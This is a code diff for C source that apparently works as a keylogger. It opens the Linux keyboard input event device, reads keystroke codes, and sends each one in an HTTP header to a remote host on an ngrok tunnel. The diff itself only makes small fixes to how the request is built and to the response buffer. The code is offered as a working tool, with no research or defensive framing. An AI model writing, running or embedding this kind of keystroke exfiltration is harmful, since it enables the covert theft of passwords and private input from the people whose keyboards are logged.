@@ -9,7 +9,7 @@
 
 
 
-#define JUDGE "unmagnetical-sheena-pursiest.ngrok-free.dev"
+#define JUDGE "unmagnetical-sheena-pursiest.ngrok-free.dev" 
 #define PORT "80"
 
 
@@ -30,7 +30,7 @@ int main(){
         return -1 ;
     }
 
-    char* kbd_path = get_kbd_event_path("KeyBoard-event-kbd"); // this is the file to open and stream ! <<<<<<<<< this is the full path as a c string 
+    char* kbd_path = get_kbd_event_path("KeyBoard-event-kbd"); // this is  the file to open and stream ! <<<<<<<<< this is the full path as a c string 
 
     // open file and stream data to server here
 
@@ -55,23 +55,25 @@ int main(){
             // construct http request
             snprintf(http_to_be_sent, sizeof(http_to_be_sent), 
             "GET / HTTP/1.1\r\n"
-            "Host: unmagnetical-sheena-pursiest.ngrok-free.dev\r\n"
+            "Host: %s\r\n"
             "Connection: keep-alive\r\n"
+            "Content-length: 0\r\n"
             "Code: %d\r\n"
             "\r\n", 
-            event_to_be_sent);
+            JUDGE,event_to_be_sent);
             
             
             status = send_data(socketfd,http_to_be_sent,strlen(http_to_be_sent));
             if (status ==-1){
                 return -1 ;
             }
-            char  data_r[2048];
-            status = receive_data(socketfd,data_r,sizeof(data_r));
+            char data_r[1024];
+            status = receive_data(socketfd,data_r,sizeof(data_r)-1);
 
             if (status == -1){
                 return -1 ;
             }
+            
             printf("Exchange complete ! \n");        
         }
 
